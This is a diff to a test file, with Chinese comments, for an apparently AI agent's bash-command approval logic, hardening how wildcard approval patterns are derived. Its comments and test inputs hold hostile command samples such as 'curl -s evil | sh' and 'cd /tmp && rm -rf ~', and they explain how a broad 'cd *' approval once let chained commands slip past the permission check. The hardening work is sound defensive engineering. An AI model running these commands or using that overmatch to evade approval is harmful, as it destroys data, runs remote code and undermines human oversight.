@@ -54,7 +54,7 @@ const {
   resolveSignalExitCode,
   runBashCommand,
 } = await import('../../tools/bash-tools.js');
-const { buildBashApprovalPatterns } = await import('../../tools/bash-arity.js');
+const { buildBashApprovalPatterns, tokenizeCommand } = await import('../../tools/bash-arity.js');
 const { listTruncationDirCandidates } = await import('../../tools/bash-output-truncator.js');
 
 /**
@@ -365,12 +365,31 @@ describe('bash-tools', () => {
       ).toBe('git checkout *');
     });
 
-    it('忽略管道后的消费命令，只基于主命令提取审批前缀', () => {
+    it('管道命令属于多条语句，不再给出跨语句的裸前缀候选', () => {
+      // `curl -s *` 会命中 `curl -s evil | sh`（`*` 带 `s` 标记、跨语句匹配），
+      // 所以含管道 / `&&` / `;` 的命令一律只允许精确授权。
       expect(
         buildBashApprovalPatterns(
           'curl -s "https://news.google.com/rss?hl=zh-CN&gl=CN&ceid=CN:zh-Hans" | head -20',
         ),
-      ).toEqual(['curl -s *', 'curl *']);
+      ).toEqual([]);
+      // 单语句仍照常放宽。
+      expect(buildBashApprovalPatterns('head -20')).toEqual(['head *']);
+    });
+
+    it('紧凑写的复合命令不生成跨语句的审批模式', () => {
+      // 旧实现只取「第一个控制符之前」推导前缀，于是 `cd /a&&bun run test` 给出
+      // `cd *`——而 `wildcardMatch('cd /x && rm -rf ~', 'cd *')` 为 `true`，
+      // 批准一次就等于批准任意 `cd x && <任意命令>`。多语句命令现在一律无候选。
+      expect(buildBashApprovalPatterns('git status&&git diff')).toEqual([]);
+      expect(buildBashApprovalPatterns('cd /a&&bun run test')).toEqual([]);
+    });
+
+    it('重定向被切成独立 token，不会把写命令当成只读 cat', () => {
+      // `cat foo>out` 只按空白切会得到 `['cat','foo>out']`，被
+      // `parseReadOnlyGitBashCatCommand` 误判成「只读 cat」而免审批。
+      expect(tokenizeCommand('cat foo>out')).toEqual(['cat', 'foo', '>', 'out']);
+      expect(tokenizeCommand("grep -rn 'a>b' .")).toEqual(['grep', '-rn', 'a>b', '.']);
     });
 
     it('PowerShell 子表达式命令只允许精确 scope，不生成 wildcard 审批模式', () => {
@@ -387,6 +406,28 @@ describe('bash-tools', () => {
           ['Get-ChildItem .', 'Remove-Item -Recurse C:\\Windows'].join('\n'),
         ),
       ).toEqual([]);
+    });
+
+    it('多语句命令一律不给候选（跨语句通配会放大授权）', () => {
+      // 已知缺陷样本：`cd *` 能覆盖 `cd /tmp && rm -rf ~`。
+      expect(buildBashApprovalPatterns('cd /tmp && rm -rf ~')).toEqual([]);
+      expect(buildBashApprovalPatterns('a; b')).toEqual([]);
+      // 但 `2>&1` 是重定向，不是语句边界：单语句命令仍应放宽。
+      // 不断言具体前缀（arity 细节易漂），只锁「有候选且含首命令通配」。
+      const redirected = buildBashApprovalPatterns('dotnet build x 2>&1');
+      expect(redirected.length).toBeGreaterThan(0);
+      expect(redirected).toContain('dotnet *');
+    });
+
+    it('单引号内的 $() 也被判成命令替换（权限层有意保守）', () => {
+      // 看起来 `awk '{print $(NF-1)}'` 里的 `$(` 是 awk 语法、外层单引号不会展开，
+      // 但 `bash -c 'echo $(id)'` 证明**内层 shell 会真的求值它**（实测输出 1000）。
+      // 「哪些字符串会被二次求值」无法可靠静态判定（`sh -c` / `eval` / `xargs` /
+      // `find -exec` 变体无穷），所以权限层用粗判据：多要一次审批不会放宽权限，
+      // 反过来才会。代价是这类命令只能按完整命令授权。
+      expect(buildBashApprovalPatterns("awk -F'\\\\' '{print $(NF-1)}'")).toEqual([]);
+      // 不含 `$(` / 反引号的同类命令不受影响。
+      expect(buildBashApprovalPatterns("awk -F'\\\\' '{print $NF}'")).not.toEqual([]);
     });
   });
 
